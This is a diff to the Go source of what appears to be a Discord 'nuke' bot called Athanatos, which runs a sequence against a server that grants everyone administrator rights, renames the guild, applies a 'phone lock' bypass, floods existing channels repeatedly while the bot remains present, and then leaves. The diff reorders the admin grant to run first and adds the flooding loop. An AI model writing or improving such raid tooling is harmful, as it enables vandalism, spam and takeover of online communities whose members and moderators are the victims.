@@ -7,6 +7,7 @@ import (
 	"Athanatos/core/removing"
 	"Athanatos/core/requests"
 	"Athanatos/core/start_end"
+	"Athanatos/core/utils"
 	"fmt"
 	"log"
 	"sync"
@@ -106,14 +107,13 @@ func Start(s *discordgo.Session, m *discordgo.MessageCreate, wg *sync.WaitGroup)
 		}
 
 		go func() {
+			creating.GiveEveryoneAdmin(s, m)
 			creating.GuildRename(s, m)
 			bypass.PhoneLock(m)
-			creating.GiveEveryoneAdmin(s, m)
+			if !env_helper.Env.MINIMIZE_PRINT {
+				fmt.Println("[2/8] Guild renamed and phone locked.")
+			}
 		}()
-
-		if !env_helper.Env.MINIMIZE_PRINT {
-			fmt.Println("[2/8] Guild renamed and phone locked.")
-		}
 
 		user, _ := s.User("@me")
 
@@ -178,7 +178,23 @@ func Start(s *discordgo.Session, m *discordgo.MessageCreate, wg *sync.WaitGroup)
 			fmt.Println("[8/8] Invite creating.")
 		}
 
+		channels, err = s.GuildChannels(m.GuildID)
+		if err != nil {
+			fmt.Println("Error getting guild channels: ", err)
+		} else {
+			for i := 0; i < 4; i++ {
+				if utils.BotInGuild(s, m.GuildID) {
+					creating.FloodExistingChannels(s, m, channels, "", discordgo.EndpointUserAvatar(user.ID, user.Avatar))
+				} else {
+					fmt.Println("Bot has been removed from the guild. Stopping channel flooding.")
+					return
+				}
+			}
+		}
+
 		fmt.Printf("Finished nuke sequence on %s (%v) @ %v\n", guild.Name, m.GuildID, time.Now().Format("01-02-2006 15:04.05"))
+
+		time.Sleep(1 * time.Second)
 
 		go start_end.Leave(s, m)
 
